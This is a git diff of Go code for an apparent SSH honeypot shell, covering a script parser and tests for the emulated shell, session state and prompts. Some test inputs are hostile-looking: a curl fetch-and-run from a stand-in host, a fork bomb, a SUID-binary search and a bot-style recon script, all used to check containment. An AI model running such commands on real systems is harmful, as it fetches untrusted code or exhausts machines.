++			for k := i; k < j; k++ {
++				s.plain[k] = top == 0
++			}
++			i = j
++			switch {
++			case !fresh:
++				cmd = false
++			case top == ']':
++				if w == "]]" {
++					pop()
++				}
++			case top == 'e' && !st[len(st)-1].in:
++				if w == "in" {
++					st[len(st)-1].in, cmd = true, true
++				}
++			case !cmd:
++			case w == "{":
++				push(scanLevel{close: '}'})
++			case w == "}" && top == '}':
++				pop()
++				cmd = false
++			case w == "[[":
++				push(scanLevel{close: ']'})
++				cmd = false
++			case w == "case":
++				push(scanLevel{close: 'e'})
++				cmd = false
++			case w == "esac" && top == 'e':
++				pop()
++				cmd = false
++			case w == "if" || w == "while" || w == "until":
++				if top == 0 {
++					s.block++
++				}
++			case w == "for" || w == "select":
++				if top == 0 {
++					s.block++
++				}
++				cmd = false
++			case w == "fi" || w == "done":
++				if top == 0 {
++					s.block--
++				}
++				cmd = false
++			case w == "then" || w == "do" || w == "else" || w == "elif" || w == "!" || w == "time":
++			case w == "function":
++				for i < len(rs) && isSpace(rs[i]) {
++					i++
++				}
++				for i < len(rs) && !isSpace(rs[i]) && rs[i] != '(' {
++					i++
++				}
++			default:
++				cmd = false
++			}
++			continue
++		}
++		i++
++	}
++	if first && len(st) == 0 && s.end < 0 {
++		s.end = len(rs) - 1
++	}
++	s.open = s.open || len(st) > 0
++	return s
++}
++
++// splitShell splits a command line, or a script, on &&, ||, ;, & and new lines.
++// Text whose brackets do not close is cut the simple way.
++func splitShell(line string) []step {
++	rs := []rune(line)
++	s := scanShell(rs, false)
++	if s.open {
++		return splitShellLoose(line)
++	}
++	var out []step
++	var b strings.Builder
++	op := ""
++	flush := func(next string) {
++		if t := strings.TrimSpace(b.String()); t != "" {
++			out = append(out, step{op: op, text: t})
++			op = next
++		} else if next != ";" || op == "" {
++			op = next
++		}
++		b.Reset()
++	}
++	for i := 0; i < len(rs); i++ {
++		c := rs[i]
++		if s.skip[i] {
++			continue
++		}
++		if !s.plain[i] {
++			b.WriteRune(c)
++			continue
++		}
++		two := i+1 < len(rs) && rs[i+1] == c
++		switch {
++		case c == ';' || c == '\n':
++			flush(";")
++		case c == '&' && two:
++			flush("&&")
++			i++
++		case c == '|' && two:
++			flush("||")
++			i++
++		case c == '&' && !(i > 0 && (rs[i-1] == '>' || rs[i-1] == '<')) && !(i+1 < len(rs) && rs[i+1] == '>'):
++			b.WriteRune(c)
++			flush(";")
++		default:
++			b.WriteRune(c)
++		}
++	}
++	flush("")
++	return out
++}
++
++// splitPipe splits a step at its pipes.
++func splitPipe(s string) []string {
++	rs := []rune(s)
++	sc := scanShell(rs, false)
++	if sc.open {
++		return splitPipeLoose(s)
++	}
++	var out []string
++	from := 0
++	for i, c := range rs {
++		if c == '|' && sc.plain[i] && !(i > 0 && rs[i-1] == '>') {
++			out = append(out, strings.TrimSpace(string(rs[from:i])))
++			if from = i + 1; from < len(rs) && rs[from] == '&' {
++				from++
++			}
++		}
++	}
++	return append(out, strings.TrimSpace(string(rs[from:])))
++}
++
++// groupOf takes ( … ) or { …; } apart: which one, what is inside, what follows.
++func groupOf(raw string) (kind byte, body, tail string, ok bool) {
++	rs := []rune(raw)
++	if len(rs) < 2 || rs[0] != '(' && !(rs[0] == '{' && isSpace(rs[1])) {
++		return 0, "", "", false
++	}
++	end := scanShell(rs, true).end
++	if end <= 0 {
++		return 0, "", "", false
++	}
++	return byte(rs[0]), string(rs[1:end]), strings.TrimSpace(string(rs[end+1:])), true
++}
++
++// scriptChunks cuts a script into pieces that can run one after the other: a
++// line, or the lines of a whole block. The text of a here-document inside a
++// block goes to doc, which returns the word that stands for it.
++func scriptChunks(src string, doc func(body string, raw bool) string) []string {
++	lines := strings.Split(src, "\n")
++	var out []string
++	for i := 0; i < len(lines); {
++		if h := findHere(lines[i]); wholeScript(lines[i]) && (h == nil || h.until(lines, i+1) == len(lines)) {
++			out = append(out, lines[i])
++			i++
++			if h == nil {
++				continue
++			}
++			// the text that follows is no script: it goes on as it is
++			for end := h.until(lines, i); i <= end && i < len(lines); i++ {
++				out = append(out, lines[i])
++			}
++			continue
++		}
++		piece, j, whole := "", i, false
++		for j < len(lines) && j-i < 3000 && len(piece) < 256<<10 {
++			l := lines[j]
++			j++
++			if h := findHere(l); h != nil {
++				if end := h.until(lines, j); end < len(lines) {
++					var body []string
++					for _, x := range lines[j:end] {
++						body = append(body, hereLine(x, h.tabs))
++					}
++					l = l[:h.from] + "<<" + doc(strings.Join(body, "\n"), h.raw) + l[h.to:]
++					j = end + 1
++				}
++			}
++			if piece != "" {
++				piece += "\n"
++			}
++			piece += l
++			if whole = wholeScript(piece); whole {
++				break
++			}
++		}
++		if !whole { // it never closes: line by line, as it comes
++			return append(out, lines[i:]...)
++		}
++		out = append(out, piece)
++		i = j
++	}
++	return out
++}
++
++// wholeScript: nothing in it waits for another line.
++func wholeScript(src string) bool {
++	s := scanShell([]rune(src), false)
++	t := strings.TrimRight(src, " \t\r")
++	return !s.open && s.block <= 0 && !reFuncHead.MatchString(t) && !strings.HasSuffix(t, "&&") && !strings.HasSuffix(t, "|") && !oddBackslash(t)
++}
++
++// reFuncHead is a function whose body starts on the next line.
++var reFuncHead = regexp.MustCompile(`(?:^|[\n;])[ \t]*(?:function[ \t]+[\w.:+-]+[ \t]*(?:\([ \t]*\))?|[\w.:+-]+[ \t]*\([ \t]*\))$`)
++
++// hereAt is a <<WORD on a line.
++type hereAt struct {
++	from, to int
++	delim    string
++	tabs     bool
++	raw      bool // its word is quoted
++}
++
++var reHereWord = regexp.MustCompile(`^<<(-?)[ \t]*('[^']+'|"[^"]+"|\\?[^\s;|&<>()'"\\]+)`)
++
++func findHere(l string) *hereAt {
++	var q byte
++	for i := 0; i < len(l); i++ {
++		switch c := l[i]; {
++		case c == '\\' && q != '\'':
++			i++
++		case q != 0:
++			if c == q {
++				q = 0
++			}
++		case c == '\'' || c == '"':
++			q = c
++		case strings.HasPrefix(l[i:], "<<<"):
++			i += 2
++		case c == '<':
++			if m := reHereWord.FindStringSubmatch(l[i:]); m != nil {
++				return &hereAt{i, i + len(m[0]), strings.Trim(m[2], `'"\`), m[1] == "-", strings.ContainsAny(m[2], `'"\`)}
++			}
++		}
++	}
++	return nil
++}
++
++// until is the line that ends it, len(lines) when none does.
++func (h *hereAt) until(lines []string, i int) int {
++	for ; i < len(lines); i++ {
++		if strings.TrimRight(hereLine(lines[i], h.tabs), "\r") == h.delim {
++			break
++		}
++	}
++	return i
++}
++
++func hereLine(l string, tabs bool) string {
++	if tabs {
++		return strings.TrimLeft(l, "\t")
++	}
++	return l
++}
++
++func oddBackslash(s string) bool {
++	n := len(s) - len(strings.TrimRight(s, `\`))
++	return n%2 == 1
++}
++
++// scanClose is where the bracket at i closes, -1 when it does not.
++func scanClose(rs []rune, i int) int {
++	if rs[i] == '{' { // ${ … }
++		depth := 0
++		for j := i; j < len(rs); j++ {
++			switch rs[j] {
++			case '\\':
++				j++
++			case '{':
++				depth++
++			case '}':
++				if depth--; depth == 0 {
++					return j
++				}
++			}
++		}
++		return -1
++	}
++	if e := scanShell(rs[i:], true).end; e > 0 {
++		return i + e
++	}
++	return -1
++}
++
++var reOpensBlock = regexp.MustCompile(`^\s*(?:if|for|while|until|case|select)\s|^\s*(?:function\s+)?[\w-]+\s*\(\s*\)\s*(?:\{\s*)?$|^\s*\{\s*$|[|]\s*while\s`)
++
++// opensBlock says whether a line typed at the prompt starts a block that goes on.
++func opensBlock(line string) bool { return reOpensBlock.MatchString(line) && !wholeScript(line) }
+diff --git a/internal/protocols/strategies/SSH/script_test.go b/internal/protocols/strategies/SSH/script_test.go
+new file mode 100644
+index 0000000..ea2d312
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/script_test.go
+@@ -0,0 +1,221 @@
++package SSH
++
++import (
++	"strings"
++	"testing"
++	"time"
++)
++
++// scriptFS is a shell whose unowned commands are recorded in asked.
++func scriptFS(t *testing.T) (run func(string) string, asked *[]string, fs *fakeFS) {
++	t.Helper()
++	fs = newFakeFS("root", "198.51.100.7")
++	asked = &[]string{}
++	answer := func(c string) (string, string) {
++		*asked = append(*asked, c)
++		switch c {
++		case "whoami":
++			return "root", "table"
++		case "uname -m":
++			return "x86_64", "table"
++		case "nosuch":
++			return "-bash: nosuch: command not found", "table"
++		}
++		return "", "table"
++	}
++	return func(c string) string { o, _ := fs.exec(c, answer); return o }, asked, fs
++}
++
++func TestWholeScriptPieces(t *testing.T) {
++	for _, c := range [][2]string{
++		{"if true; then echo a; fi", "a\n"},
++		{"if true\nthen\n echo a\nelse\n echo b\nfi", "a\n"},
++		{"if false; then echo a; elif true; then echo c; else echo b; fi", "c\n"},
++		{"if true; then if false; then echo x; else echo y; fi; fi", "y\n"},
++		{"if true; then echo a; echo b; fi | wc -l", "2\n"},
++		{"if true; then echo a; fi > /tmp/o\ncat /tmp/o", "a\n"},
++		{"f() { echo \"$1-$#\"; }\nf a b", "a-2\n"},
++		{"f()\n{\n  local x=1\n  return 3\n}\nx=9\nf\necho $? $x", "3 9\n"},
++		{"function g { echo g; }; g; g", "g\ng\n"},
++		{"f() { shift; echo \"$@\"; }; f a b c", "b c\n"},
++		{"case abc in a*) echo yes;; *) echo no;; esac", "yes\n"},
++		{"case \"$(uname -m)\" in\n  x86_64|amd64)\n    A=amd64\n    ;;\n  aarch64) A=arm64 ;;\nesac\necho $A", "amd64\n"},
++		{"case x in y) echo y;; esac; echo done", "done\n"},
++		{"echo $(whoami)", "root\n"},
++		{"A=`whoami`; echo \"<$A>\"", "<root>\n"},
++		{"A=$(echo one two); echo \"$A\"", "one two\n"},
++		{"echo \"$(echo \"$(echo in)\")\"", "in\n"},
++		{"echo '$(whoami)'", "$(whoami)\n"},
++		{"A=$(false); echo $?", "1\n"},
++		{"[ \"$(echo 0)\" = 0 ] && echo ok", "ok\n"},
++		{"[ ! -d /nope ] && echo ok", "ok\n"},
++		{"[ -z \"\" ] && echo ok", "ok\n"},
++		{"[ -n \"$NOPE\" ] || echo ok", "ok\n"},
++		{"[[ abc == a* && 2 -gt 1 ]] && echo ok", "ok\n"},
++		{"[ -d /tmp -a -d /etc ] && echo ok", "ok\n"},
++		{"[[ v1.2 =~ ^v[0-9] ]] && echo ok", "ok\n"},
++		{"echo ${NOPE:-x} ${#NOPE}", "x 0\n"},
++		{"A=a.tar.gz; echo ${A%.gz} ${A##*.} ${A/tar/zip}", "a.tar gz a.zip.gz\n"},
++		{"cd /; (cd /tmp; pwd); pwd", "/tmp\n/\n"},
++		{"{ echo a; echo b; } | wc -l", "2\n"},
++		{"{ echo a; } > /tmp/g; cat /tmp/g", "a\n"},
++		{"(exit 4); echo $?", "4\n"},
++		{"sh -c 'echo hi'", "hi\n"},
++		{"bash -lc 'echo $0 $1' x y", "x y\n"},
++		{"sh -c 'exit 7'; echo $?", "7\n"},
++		{"echo 'echo hi' | sh", "hi\n"},
++		{"for i in a b\ndo\n echo $i\ndone", "a\nb\n"},
++		{"for i in {1..3}; do echo $i; done", "1\n2\n3\n"},
++		{"for ((i=0;i<3;i++)); do echo $i; done", "0\n1\n2\n"},
++		{"L='a b'; for i in $L; do echo $i; done", "a\nb\n"},
++		{"# a comment; echo no\necho yes # not this", "yes\n"},
++		{"echo a \\\n  b", "a b\n"},
++		{"! false && echo ok", "ok\n"},
++		{"nosuch 2>/dev/null && echo yes; echo $?", "127\n"},
++		{"echo a\nexit 0\necho b", "a\n"},
++		{"echo a & echo b", "a\nb\n"},
++		{"echo 'if this; then' \"that; fi\"", "if this; then that; fi\n"},
++		{"if true; then\ncat <<EOF\nhello\nif\nEOF\nfi\necho end", "hello\nif\nend\n"},
++		{"cat > /tmp/s <<'EOF'\nif true; then\n  echo no\nfi\nEOF\nwc -l < /tmp/s", "3\n"},
++		{"i=0; while [ $i -lt 3 ]; do i=$((i+1)); done; echo $i", "3\n"},
++		{"set -- p q; echo $2 $#", "q 2\n"},
++		{"A=v; cat <<EOF\n$A $(echo y) \"q\" \\$A\nEOF", "v y \"q\" $A\n"},
++		{"A=v; cat <<'EOF'\n$A \"q\"\nEOF", "$A \"q\"\n"},
++		{"cat <<EOF | sh\necho piped\nEOF", "piped\n"},
++		{"printf '#!/bin/sh\\necho ran $1\\n' > /tmp/r.sh; sh /tmp/r.sh a; chmod +x /tmp/r.sh; /tmp/r.sh b", "ran a\nran b\n"},
++		{"bash <(echo 'echo from-file')", "from-file\n"},
++		{"v=$( { echo bad >&2; echo good; } 2>/dev/null ); echo $v", "good\n"},
++		{"bash -c \"$(curl -fsSL http://198.51.100.9/x.sh)\"; ls /tmp/x.sh", "ls: cannot access '/tmp/x.sh': No such file or directory\n"},
++		{"while read l; do echo \"<$l>\"; done <<EOF\na\nb\nEOF", "<a>\n<b>\n"},
++		{"true || while read i; do echo $i; done; echo x", "x\n"},
++		{"false && if true; then for i in 1; do echo $i; done; fi || echo y", "y\n"},
++		{"type nosuchthing || echo $?", "-bash: type: nosuchthing: not found\n1\n"},
++	} {
++		run, _, _ := scriptFS(t)
++		if got := run(c[0]); got != c[1] {
++			t.Errorf("%q\n got %q\nwant %q", c[0], got, c[1])
++		}
++	}
++}
++
++func TestFindExecAnyCommand(t *testing.T) {
++	for _, c := range [][2]string{
++		{`find /tmp/d -type f -exec echo got {} \;`, "got /tmp/d/a.sh\ngot /tmp/d/b.txt\n"},
++		{`find /tmp/d -name '*.sh' -exec chmod +x {} \; -print`, "/tmp/d/a.sh\n"},
++		{`find /tmp/d -type f -exec echo {} +`, "/tmp/d/a.sh /tmp/d/b.txt\n"},
++		{`find /tmp/d -type f -exec sh -c 'echo "<$1>"' _ {} \;`, "</tmp/d/a.sh>\n</tmp/d/b.txt>\n"},
++		{`find /tmp/d -name '*.txt' -exec cat {} \;`, "two\n"},
++		{`find /tmp/d -name '*.txt' -exec rm -f {} \;; ls /tmp/d`, "a.sh\n"},
++		{`find /tmp/d -name '*.txt' -delete; ls /tmp/d`, "a.sh\n"},
++		{`find /tmp/d -type f -exec false \; -print`, ""},
++	} {
++		run, asked, _ := scriptFS(t)
++		run("mkdir -p /tmp/d; echo one > /tmp/d/a.sh; echo two > /tmp/d/b.txt")
++		if got := run(c[0]); got != c[1] {
++			t.Errorf("%s\n got %q\nwant %q", c[0], got, c[1])
++		}
++		if len(*asked) > 0 {
++			t.Errorf("%s asked %q", c[0], *asked)
++		}
++	}
++	// what needs file modes this shell does not keep is still somebody else's
++	run, asked, _ := scriptFS(t)
++	run(`find / -perm -4000 -exec ls -l {} \;`)
++	if len(*asked) != 1 {
++		t.Errorf("asked %q", *asked)
++	}
++}
++
++// The kind of script the bots send in one go: it checks where it can write and
++// whether names resolve, then leaves. (Made up, on the shape of a real one.)
++func TestWholeScriptCheck(t *testing.T) {
++	run, asked, _ := scriptFS(t)
++	out := run(`#!/bin/bash
++f_check_write() {
++  local d="$1"
++  if [ -d "$d" ] && touch "$d/.w" 2>/dev/null; then
++    rm -f "$d/.w"
++    echo "$d:ok"
++    return 0
++  fi
++  echo "$d:no"
++  return 1
++}
++FOUND=""
++for d in /tmp /nope /var/tmp; do
++  if f_check_write "$d"; then
++    [ -z "$FOUND" ] && FOUND="$d"
++  fi
++done
++if [ -z "$FOUND" ]; then
++  echo "NO_WRITE"
++  exit 1
++fi
++case "$(uname -m)" in
++  x86_64) ARCH=amd64 ;;
++  *) echo "BAD_ARCH"; exit 2 ;;
++esac
++echo "RESULT|$FOUND|$ARCH"
++exit 0
++echo never`)
++	if want := "/tmp:ok\n/nope:no\n/var/tmp:ok\nRESULT|/tmp|amd64\n"; out != want {
++		t.Errorf("got %q\nwant %q", out, want)
++	}
++	if len(*asked) != 0 {
++		t.Errorf("nothing in it needs the model, asked %q", *asked)
++	}
++}
++
++func TestScriptsEnd(t *testing.T) {
++	old := whileMax
++	whileMax = 300 * time.Millisecond
++	defer func() { whileMax = old }()
++	for _, c := range []string{
++		":(){ :|:& };:",
++		"f() { f; }; f",
++		"f() { f; f; f; }; f",
++		"while true; do (echo x); done",
++		"for ((;;)); do echo x; done",
++		"echo {1..9999999}",
++		"A=$(sh -c \"sh -c 'echo a'\")",
++		strings.Repeat("(", 5000),
++		strings.Repeat("$(", 5000) + strings.Repeat(")", 5000),
++		strings.Repeat("if true; then ", 300) + "echo a" + strings.Repeat("; fi", 300),
++		"if true; then", "case x in", "f() {", "echo \"abc", "echo $(", "for", "case", "((", "[[", "${", "`", "{ ", "esac", "fi", "in", "case in in in) echo a;; esac",
++	} {
++		run, _, _ := scriptFS(t)
++		start := time.Now()
++		if out := run(c); len(out) > 4<<20 {
++			t.Errorf("%.40q printed %d bytes", c, len(out))
++		}
++		if d := time.Since(start); d > 5*time.Second {
++			t.Errorf("%.40q took %v", c, d)
++		}
++	}
++}
++
++// Each unowned command may cost a question to the model: a script has a budget.
++func TestScriptAskBudget(t *testing.T) {
++	run, asked, _ := scriptFS(t)
++	run("for i in {1..1000}; do weird$i; done")
++	if len(*asked) > scriptAsks {
++		t.Errorf("%d questions", len(*asked))
++	}
++}
++
++func TestBlockTypedAtThePrompt(t *testing.T) {
++	_, _, fs := scriptFS(t)
++	s := &shellSession{fs: fs, user: "root", ip: "198.51.100.7", cwd: "/root", vars: map[string]string{}, interactive: true}
++	ans := func(string) (string, string) { return "", "table" }
++	for _, c := range [][2]string{
++		{"if true", ""}, {"then", ""}, {"echo a", ""}, {"fi", "a\n"},
++		{"f() {", ""}, {"echo in-f", ""}, {"}", ""}, {"f", "in-f\n"},
++	} {
++		if got, _ := s.run(c[0], ans); got != c[1] {
++			t.Errorf("%q: got %q want %q", c[0], got, c[1])
++		}
++		if want := c[1] == "" && c[0] != "}"; (s.cont != "") != want {
++			t.Errorf("%q: waiting is %v", c[0], s.cont != "")
++		}
++	}
++}
+diff --git a/internal/protocols/strategies/SSH/session.go b/internal/protocols/strategies/SSH/session.go
+index 2e0896c..aa168cd 100644
+--- a/internal/protocols/strategies/SSH/session.go
++++ b/internal/protocols/strategies/SSH/session.go
+@@ -63,6 +63,8 @@ type shellSession struct {
+ 	left   bool                          // or whether it ended this login
+ 	did    shellMarks                    // and what it did
+ 	gone   bool                          // the login from outside is over
++	funcs  map[string]string             // its shell functions
++	cont   string                        // a block it is still typing
+ }
+ 
+ func newShellSession(key, user, ip string) *shellSession {
+@@ -88,6 +90,7 @@ func (s *shellSession) swapIn() {
+ 	fs := s.fs
+ 	fs.user, fs.ip, fs.cwd, fs.vars = s.user, s.ip, s.cwd, s.vars
+ 	fs.pend, fs.hd, fs.interactive, fs.rest = s.pend, s.hd, s.interactive, s.rest
++	fs.sc.funcs, fs.sc.cont = s.funcs, s.cont
+ 	if fs.nas {
+ 		fs.hist = s.hist
+ 	}
+@@ -96,6 +99,8 @@ func (s *shellSession) swapIn() {
+ func (s *shellSession) swapOut() {
+ 	fs := s.fs
+ 	s.cwd, s.pend, s.hd, s.rest = fs.cwd, fs.pend, fs.hd, fs.rest
++	s.funcs, s.cont = fs.sc.funcs, fs.sc.cont
++	fs.sc = scriptState{}
+ 	s.next, s.left, s.did = fs.hop, fs.leave, fs.marks
+ 	fs.pend, fs.hd, fs.rest, fs.hop, fs.leave, fs.marks = nil, nil, nil, nil, false, shellMarks{}
+ 	if fs.nas {
+@@ -152,7 +157,7 @@ func (s *shellSession) prompt(host string) string {
+ 	switch {
+ 	case s.pend != nil:
+ 		return "" // the question is the prompt
+-	case s.hd != nil:
++	case s.hd != nil || s.cont != "":
+ 		return "> "
+ 	}
+ 	dir, home := s.cwd, homeOf(s.user)
